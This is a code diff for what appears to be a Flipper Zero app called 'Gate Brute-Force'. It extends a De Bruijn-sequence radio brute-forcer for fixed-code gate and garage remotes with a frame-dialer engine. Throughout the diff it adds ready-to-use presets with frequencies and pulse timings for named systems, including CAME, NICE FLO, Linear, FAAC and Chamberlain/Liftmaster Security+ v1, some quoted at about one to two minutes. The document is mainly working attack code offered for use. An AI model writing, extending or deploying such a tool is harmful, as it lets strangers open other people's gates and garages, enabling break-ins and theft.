@@ -1,11 +1,21 @@
 /**
- * Gate De Bruijn — fixed-code OOK brute forcer.
+ * Gate Brute-Force — fixed-code OOK attack tool. Two engines:
  *
- * Transmits a De Bruijn sequence so every N-symbol fixed code is presented with
- * ~N times fewer symbols than naive frame-by-frame dialing. Fixed-code only:
- * useless against rolling-code gates (KeeLoq / Somfy etc.) by design.
+ *  - De Bruijn sweep: every N-symbol code presented with ~N times fewer symbols
+ *    than naive dialing. Only defeats frame-less sliding-window receivers with
+ *    simple PWM / PT2262 symbols (CAME, NICE FLO, Holtek HT12, Ansonic, Linear,
+ *    FAAC TM, Princeton).
+ *  - Frame dialer: enumerates the whole code space and sends each candidate as
+ *    a complete, correctly-framed packet (built by gate_frame, reversed from the
+ *    in-tree encoder). Handles framed systems the sweep cannot — Chamberlain /
+ *    Liftmaster Security+ v1 (2^7..2^9, ~1-2 min).
+ *
+ * Fixed-code only: useless against rolling-code gates (KeeLoq / Somfy / BFT
+ * Mitto / Nice FloR-S / CAME Atomo / FAAC SLH) by design.
  */
 #include "gate_debruijn_tx.h"
+#include "gate_dialer_tx.h"
+#include "gate_frame.h"
 #include "gate_waveform.h"
 #include "gate_analyze.h"
 #include "debruijn.h"
@@ -75,23 +85,35 @@ static const char* const PASS_LABELS[] = {"1", "2", "3", "5", "10"};
 typedef struct {
     const char* name;
     uint32_t freq;
-    uint8_t enc_idx; /* index into ENC_LABELS */
-    uint8_t n;
+    uint8_t enc_idx; /* index into ENC_LABELS (sweep only) */
+    uint8_t n; /* sweep: De Bruijn code length. dial: code bit-width (nbits). */
     uint32_t te_short;
     uint32_t te_long;
+    uint8_t mode; /* 0 = De Bruijn sweep, 1 = frame dialer */
+    uint8_t dial_kind; /* GateFrameKind, dial mode only */
 } Preset;
 
+#define PMODE_SWEEP 0u
+#define PMODE_DIAL  1u
+
 static const Preset PRESETS[] = {
-    {"Custom", 433920000, 0, 12, 350, 700}, /* index 0 = no override sentinel */
-    {"CAME 12", 433920000, 0, 12, 320, 640},
-    {"NICE FLO 12", 433920000, 0, 12, 700, 1400},
-    {"Holtek 12", 433920000, 0, 12, 320, 640},
-    {"Ansonic 12", 433920000, 0, 12, 555, 1111},
-    {"Linear 10", 300000000, 0, 10, 500, 1500},
-    {"Linear D3 8", 310000000, 0, 8, 500, 2000},
-    {"PT2262 10 /F", 433920000, 2, 10, 390, 1170},
-    {"FAAC TM 12", 433920000, 0, 12, 400, 800},
-    {"CAME-fast 12", 433920000, 0, 12, 250, 500},
+    {"Custom", 433920000, 0, 12, 350, 700, PMODE_SWEEP, 0}, /* index 0 = no override */
+    /* --- De Bruijn sweep (frame-less PWM / PT2262 receivers) --- */
+    {"CAME 12", 433920000, 0, 12, 320, 640, PMODE_SWEEP, 0},
+    {"NICE FLO 12", 433920000, 0, 12, 700, 1400, PMODE_SWEEP, 0},
+    {"Holtek HT12", 433920000, 0, 12, 320, 640, PMODE_SWEEP, 0},
+    {"Ansonic 12", 433920000, 0, 12, 555, 1111, PMODE_SWEEP, 0},
+    {"Linear 10 300", 300000000, 0, 10, 500, 1500, PMODE_SWEEP, 0},
+    {"Linear 10 310", 310000000, 0, 10, 500, 1500, PMODE_SWEEP, 0},
+    {"Linear D3 8", 310000000, 0, 8, 500, 2000, PMODE_SWEEP, 0},
+    {"PT2262 10 /F", 433920000, 2, 10, 390, 1170, PMODE_SWEEP, 0},
+    {"FAAC TM 12", 433920000, 0, 12, 400, 800, PMODE_SWEEP, 0},
+    {"CAME-fast 12", 433920000, 0, 12, 250, 500, PMODE_SWEEP, 0},
+    /* --- frame dialer (framed receivers the sweep cannot defeat) --- */
+    {"Chamberln 9 390", 390000000, 0, 9, 1000, 3000, PMODE_DIAL, GateFrameChamberlain},
+    {"Chamberln 8 390", 390000000, 0, 8, 1000, 3000, PMODE_DIAL, GateFrameChamberlain},
+    {"Chamberln 7 390", 390000000, 0, 7, 1000, 3000, PMODE_DIAL, GateFrameChamberlain},
+    {"Chamberln 9 315", 315000000, 0, 9, 1000, 3000, PMODE_DIAL, GateFrameChamberlain},
 };
 #define PRESET_COUNT (sizeof(PRESETS) / sizeof(PRESETS[0]))
 
@@ -109,6 +131,7 @@ typedef struct {
     uint32_t airtime_ms;
     bool done;
     bool error;
+    bool is_dialer;
     char err[48];
 } TxModel;
 
@@ -145,6 +168,10 @@ typedef struct {
     FuriTimer* timer;
     FuriTimer* an_timer;
     GateDebruijnTx* tx;
+    GateDialerTx* dialer;
+    bool is_dialer; /* selected preset uses the frame dialer */
+    uint8_t dial_nbits;
+    uint8_t dial_kind;
 
     /* RX capture */
     GatePulse* rxbuf;
@@ -218,7 +245,10 @@ static void cfg_preset_cb(VariableItem* item) {
     uint8_t i = variable_item_get_current_value_index(item);
     app->preset_idx = i;
     variable_item_set_current_value_text(item, PRESETS[i].name);
-    if(i == 0) return; /* Custom: leave the rest as-is */
+    if(i == 0) { /* Custom: manual sweep, keep the other fields as-is */
+        app->is_dialer = false;
+        return;
+    }
 
     const Preset* p = &PRESETS[i];
     app->freq_idx = idx_of_u32(FREQS, FREQ_COUNT, p->freq);
@@ -226,6 +256,9 @@ static void cfg_preset_cb(VariableItem* item) {
     app->n_idx = (uint8_t)(p->n - N_MIN);
     app->tes_idx = idx_of_u32(TES_SHORT, TES_SHORT_COUNT, p->te_short);
     app->tel_idx = idx_of_u32(TES_LONG, TES_LONG_COUNT, p->te_long);
+    app->is_dialer = (p->mode == PMODE_DIAL);
+    app->dial_nbits = p->n;
+    app->dial_kind = p->dial_kind;
     refresh_config_items(app);
 }
 static void cfg_freq_cb(VariableItem* item) {
@@ -259,12 +292,43 @@ static void cfg_passes_cb(VariableItem* item) {
     variable_item_set_current_value_text(item, PASS_LABELS[app->passes_idx]);
 }
 
+/* ---- TX lifecycle dispatch: route to the De Bruijn or dialer engine ---- */
+static void txl_free(App* app) {
+    if(app->tx) {
+        gate_debruijn_tx_free(app->tx);
+        app->tx = NULL;
+    }
+    if(app->dialer) {
+        gate_dialer_tx_free(app->dialer);
+        app->dialer = NULL;
+    }
+}
+static bool txl_active(App* app) {
+    return app->tx || app->dialer;
+}
+static void txl_stop(App* app) {
+    if(app->tx) gate_debruijn_tx_stop(app->tx);
+    if(app->dialer) gate_dialer_tx_stop(app->dialer);
+}
+static float txl_progress(App* app) {
+    return app->is_dialer ? gate_dialer_tx_progress(app->dialer) :
+                            gate_debruijn_tx_progress(app->tx);
+}
+static uint16_t txl_pass(App* app) {
+    return app->is_dialer ? gate_dialer_tx_current_pass(app->dialer) :
+                            gate_debruijn_tx_current_pass(app->tx);
+}
+static bool txl_complete(App* app) {
+    return app->is_dialer ? gate_dialer_tx_is_complete(app->dialer) :
+                            gate_debruijn_tx_is_complete(app->tx);
+}
+
 /* ---------- transmit view ---------- */
 static void tx_draw_cb(Canvas* canvas, void* model) {
     TxModel* m = model;
     canvas_clear(canvas);
     canvas_set_font(canvas, FontPrimary);
-    canvas_draw_str(canvas, 2, 10, "Gate De Bruijn");
+    canvas_draw_str(canvas, 2, 10, m->is_dialer ? "Gate Dialer" : "Gate De Bruijn");
     canvas_set_font(canvas, FontSecondary);
 
     if(m->error) {
@@ -281,7 +345,7 @@ static void tx_draw_cb(Canvas* canvas, void* model) {
         "%lu.%02lu MHz %s N=%u",
         (unsigned long)(m->freq / 1000000UL),
         (unsigned long)((m->freq % 1000000UL) / 10000UL),
-        m->k == 2 ? "bin" : "tri",
+        m->is_dialer ? "Chamb" : (m->k == 2 ? "bin" : "tri"),
         (unsigned)m->n);
     canvas_draw_str(canvas, 2, 22, line);
 
@@ -303,14 +367,14 @@ static void tx_draw_cb(Canvas* canvas, void* model) {
 
 static void tx_timer_cb(void* ctx) {
     App* app = ctx;
-    if(!app->tx) return;
+    if(!txl_active(app)) return;
 
-    float progress = gate_debruijn_tx_progress(app->tx);
-    uint16_t pass = gate_debruijn_tx_current_pass(app->tx);
-    bool complete = gate_debruijn_tx_is_complete(app->tx);
+    float progress = txl_progress(app);
+    uint16_t pass = txl_pass(app);
+    bool complete = txl_complete(app);
 
     if(complete) {
-        gate_debruijn_tx_stop(app->tx);
+        txl_stop(app);
         furi_timer_stop(app->timer);
         notification_message(app->notif, &sequence_success);
         progress = 1.0f;
@@ -331,7 +395,7 @@ static bool tx_input_cb(InputEvent* event, void* ctx) {
     App* app = ctx;
     if(event->type == InputTypeShort && event->key == InputKeyBack) {
         furi_timer_stop(app->timer);
-        if(app->tx) gate_debruijn_tx_stop(app->tx);
+        txl_stop(app);
         notification_message(app->notif, &sequence_reset_rgb);
         view_dispatcher_switch_to_view(app->vd, ViewConfig);
         return true;
@@ -339,10 +403,14 @@ static bool tx_input_cb(InputEvent* event, void* ctx) {
     return false;
 }
 
+static void start_dialer(App* app);
+
 static void start_transmission(App* app) {
-    if(app->tx) {
-        gate_debruijn_tx_free(app->tx);
-        app->tx = NULL;
+    txl_free(app);
+
+    if(app->is_dialer) {
+        start_dialer(app);
+        return;
     }
 
     GateDebruijnTxConfig cfg = {
@@ -382,6 +450,7 @@ static void start_transmission(App* app) {
             m->airtime_ms = airtime;
             m->done = false;
             m->error = error;
+            m->is_dialer = false;
             strncpy(m->err, err, sizeof(m->err) - 1);
             m->err[sizeof(m->err) - 1] = '\0';
         },
@@ -391,6 +460,66 @@ static void start_transmission(App* app) {
     if(error) return;
 
     if(!gate_debruijn_tx_start(app->tx)) {
+        with_view_model(
+            app->tx_view,
+            TxModel * m,
+            {
+                m->error = true;
+                strncpy(m->err, "TX failed / not\nallowed here", sizeof(m->err) - 1);
+            },
+            true);
+        return;
+    }
+    notification_message(app->notif, &sequence_blink_start_magenta);
+    furi_timer_start(app->timer, furi_ms_to_ticks(100));
+}
+
+static void start_dialer(App* app) {
+    GateDialerTxConfig cfg = {
+        .frequency = FREQS[app->freq_idx],
+        .kind = (GateFrameKind)app->dial_kind,
+        .nbits = app->dial_nbits,
+        .repeats = 3, /* real remotes burst each frame ~3x */
+        .passes = PASSES[app->passes_idx],
+    };
+
+    app->dialer = gate_dialer_tx_alloc(&cfg);
+
+    bool error = false;
+    char err[48] = {0};
+    uint32_t codes = 0, airtime = 0;
+    if(!app->dialer) {
+        error = true;
+        snprintf(err, sizeof(err), "Bad dial params\n(nbits=%u)", (unsigned)cfg.nbits);
+    } else {
+        codes = gate_dialer_tx_codes(app->dialer);
+        airtime = gate_dialer_tx_airtime_ms(app->dialer);
+    }
+
+    with_view_model(
+        app->tx_view,
+        TxModel * m,
+        {
+            m->progress = 0.0f;
+            m->pass = 1;
+            m->passes = cfg.passes;
+            m->codes = codes;
+            m->freq = cfg.frequency;
+            m->k = 2;
+            m->n = cfg.nbits;
+            m->airtime_ms = airtime;
+            m->done = false;
+            m->error = error;
+            m->is_dialer = true;
+            strncpy(m->err, err, sizeof(m->err) - 1);
+            m->err[sizeof(m->err) - 1] = '\0';
+        },
+        true);
+
+    view_dispatcher_switch_to_view(app->vd, ViewTx);
+    if(error) return;
+
+    if(!gate_dialer_tx_start(app->dialer)) {
         with_view_model(
             app->tx_view,
             TxModel * m,
@@ -697,7 +826,7 @@ static void app_free(App* app) {
     an_stop_rx(app);
     furi_timer_free(app->timer);
     furi_timer_free(app->an_timer);
-    if(app->tx) gate_debruijn_tx_free(app->tx);
+    txl_free(app);
     free(app->rxbuf);
 
     view_dispatcher_remove_view(app->vd, ViewConfig);
